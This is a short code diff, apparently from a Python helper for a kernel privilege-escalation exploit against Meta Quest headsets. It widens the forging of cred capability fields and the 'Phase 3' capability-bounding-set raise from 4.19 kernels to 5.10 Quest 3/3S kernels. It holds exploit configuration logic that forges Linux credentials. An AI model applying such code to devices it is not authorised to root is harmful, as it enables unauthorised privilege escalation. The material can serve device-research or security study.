@@ -1016,10 +1016,15 @@ def main():
                   file=sys.stderr)
 
         cred_alloc = (cred_size + 63) & ~63   # cred_jar uses SLAB_HWCACHE_ALIGN (64B line)
-        # Q2 and Quest Pro use the 4.19 kernel and need the Phase 3 cap_bset /
-        # cap_inheritable raise so a root exec keeps the forged capabilities.
-        # Keep this off for the 5.10 Quest 3/3S targets.
-        cap_bset_raise = bool(release and release.startswith("4.19"))
+        # Q2/Quest Pro (4.19) normally start with CapBnd=0xc0 and a locked
+        # SECURE_NOROOT.  Factory-reset/relocked Quest 3/3S (5.10) shells can
+        # also start with CapBnd=0xc0 without the securebits lock.  The exploit
+        # checks CapBnd/securebits at runtime and skips Phase 3 when the shell
+        # already has the capabilities needed by the root child, so emit the
+        # extra cred offsets for both kernel families.
+        cap_bset_raise = bool(release and
+                              (release.startswith("4.19") or
+                               release.startswith("5.10")))
         cred_cap_fields = {
             "cap_permitted": hex(need(cred_fields, "cap_permitted", "cred")),
             "cap_effective": hex(need(cred_fields, "cap_effective", "cred")),
